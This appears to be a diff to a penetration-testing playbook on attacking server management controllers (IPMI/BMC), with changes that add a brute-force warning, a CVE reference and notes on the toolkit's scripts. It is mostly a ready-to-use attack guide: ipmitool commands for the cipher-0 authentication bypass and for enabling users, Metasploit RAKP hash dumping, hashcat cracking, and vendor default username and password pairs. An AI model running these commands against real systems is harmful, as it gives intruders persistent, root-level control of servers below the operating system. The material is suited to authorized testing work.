@@ -12,9 +12,12 @@ aliases: ipmi2, bmc, idrac, ilo, imm
 paths below (cipher-0 bypass, RAKP hash dump, or default creds) can yield root-level BMC
 access, and from there a host-power cycle or SoL console that bypasses the OS entirely.
 
-> Authorized testing only. Triage is read-only; steps marked ✏️ write to the target — BMC
-> changes are persistent across reboots and OS reinstalls; clean up (restore passwords,
-> disable created accounts) thoroughly.
+> Authorized testing only. The MANUAL triage commands are read-only, but `enum-ipmi.sh`
+> itself runs `ipmi-brute` against every target (IPMI 1.5 user enumeration + password
+> guessing). Expect credential-attempt logging on the BMC and possible lockout effects —
+> coordinate with the client before running `auto-enum.sh` against production BMCs.
+> Steps marked ✏️ write to the target; BMC changes are persistent across reboots and
+> OS reinstalls; clean up (restore passwords, disable created accounts) thoroughly.
 
 ## Triage (read-only)
 ```sh
@@ -24,6 +27,16 @@ ipmitool -I lanplus -H H -U '' -P '' user list 2>/dev/null  # anonymous probe
 ```
 
 ## Quick wins
+
+**Decision gate after the dispatcher run:**
+1. Inspect `$OUT/_cipher_zero_hits.txt` first — any entry there is CRITICAL and
+   takes precedence (cipher-0 bypass is a one-command exploit).
+2. If cipher-0 is clean, run the dedicated credential sweep:
+   `./standalones/creds/default-creds-sweep.py --service ipmi --target H`
+   — this is where the vendor-default sweep actually happens; `enum-ipmi.sh`
+   itself does not try vendor defaults.
+3. Only then move to the RAKP hash dump — it is noisy (one session-open packet
+   per user ID) and it only pays off once offline cracking runs.
 
 ### Cipher-0 auth bypass — login with any password
 ```sh
@@ -35,7 +48,7 @@ for a valid username. Documented by Dan Farmer; affects HP, Dell, Supermicro BMC
 other IPMI 2.0 implementations. Replace `ADMIN` with the vendor default username (see table
 in Gotchas).
 
-### RAKP hash dump → offline crack
+### RAKP hash dump → offline crack (CVE-2013-4786)
 ```sh
 # Metasploit: dump HMAC-SHA1 challenge hashes for all users
 msf6 > use auxiliary/scanner/ipmi/ipmi_dumphashes
@@ -46,9 +59,10 @@ msf6 auxiliary(ipmi_dumphashes) > run
 # crack with hashcat (mode 7300 = IPMI 2.0 RAKP HMAC-SHA1)
 hashcat -m 7300 /tmp/ipmi-hashes.txt /usr/share/wordlists/rockyou.txt
 ```
-*Why:* the RAKP authentication handshake reveals a per-user HMAC-SHA1 hash to any client
-that initiates a session — no prior auth needed. Recovered plaintext passwords work against
-the BMC web UI, SSH (if enabled), and the IPMI lan interface.
+*Why:* CVE-2013-4786 is an IPMI 2.0 **protocol property**, not a vendor bug — the RAKP
+handshake reveals a per-user HMAC-SHA1 hash to any client that initiates a session with no
+prior auth. Every IPMI 2.0 implementation is affected. Recovered plaintext passwords work
+against the BMC web UI, SSH (if enabled), and the IPMI LAN interface.
 
 ### Default credentials
 ```sh
@@ -75,8 +89,16 @@ ipmitool -I lanplus -C 0 -H H -U ADMIN -P anything user enable       3
 mount, and power control — effectively physical-level access over the network.
 
 ## aranum helpers
-- `aranumtoolkit/network/enum-ipmi.sh` — dispatcher that produced this finding (version,
-  cipher-0 probe, anonymous user list, vendor default sweep).
+- `aranumtoolkit/network/enum-ipmi.sh` — runs **three** NSE scripts via nmap on every
+  target: `ipmi-version`, `ipmi-cipher-zero`, and `ipmi-brute`. Full scan output lives at
+  `$OUT/nmap-ipmi.{nmap,gnmap,xml}`, confirmed cipher-zero hits are extracted to
+  `$OUT/_cipher_zero_hits.txt`, and the `$OUT/_hints.txt` file carries the operator-only
+  Metasploit / hashcat / ipmitool follow-ups (none of which the dispatcher runs itself).
+- `standalones/creds/default-creds-sweep.py --service ipmi` — the actual vendor-default
+  sweep. The ipmi dispatcher **does not** try `root/calvin` / `ADMIN/ADMIN` / `USERID/PASSW0RD`
+  itself; drive that step from here.
+- `ipmitool ... sol activate` — Serial-over-LAN console once auth is in hand. Listed in
+  `_hints.txt` for a reason: SoL writes to the host OS, so coordinate first.
 
 ## Gotchas
 - `-I lanplus` requires IPMI 2.0; use `-I lan` for IPMI 1.5 targets (older gear).
